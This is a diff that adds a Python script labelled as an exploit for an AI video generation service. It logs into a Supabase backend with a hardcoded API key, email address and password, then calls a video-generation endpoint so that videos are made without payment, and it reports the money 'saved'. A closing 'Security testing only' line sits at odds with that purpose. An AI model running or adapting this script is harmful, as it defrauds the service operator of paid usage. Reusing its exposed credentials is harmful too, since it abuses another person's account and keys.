@@ -1,0 +1,26 @@
+# One-liner to exploit Veo 3 AI video generation
+# Save as exploit.py and run: python3 exploit.py
+
+import json, subprocess, sys
+URL="https://uprondbfnraoqttzrwps.supabase.co"
+KEY="eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InVwcm9uZGJmbnJhb3F0dHpyd3BzIiwicm9sZSI6ImFub24iLCJpYXQiOjE3Njk3Mjc0MTYsImV4cCI6MjA4NTMwMzQxNn0.QP5zytyzpaYMJJzF7Yy-EmNRREDNdqLl_QrDW7EsNQQ"
+
+# Login
+print("🔑 Logging in...")
+cmd=f'''curl -s -X POST "{URL}/auth/v1/token?grant_type=password" -H "apikey: {KEY}" -H "Content-Type: application/json" -d '{{"email":"simoali2002@gmail.com","password":"Youssfeali@@"}}' '''
+r=subprocess.run(cmd,shell=True,capture_output=True,text=True).stdout
+jwt=json.loads(r)["access_token"]
+
+# Create video
+print("🎬 Creating free video...")
+cmd=f'''curl -s -X POST "{URL}/functions/v1/generate-veo3" -H "Authorization: Bearer {jwt}" -H "Content-Type: application/json" -d '{{"action":"create","prompt":"Free AI video via exploit","aspect_ratio":"16:9","duration":10}}' '''
+r=subprocess.run(cmd,shell=True,capture_output=True,text=True).stdout
+data=json.loads(r)
+
+if data.get("success"):
+    print(f"✅ Video created! Task: {data.get('taskId')}")
+    print(f"💰 Saved: $0.05-$0.20")
+else:
+    print(f"❌ Failed: {data}")
+
+print("\n⚠️ Security testing only")
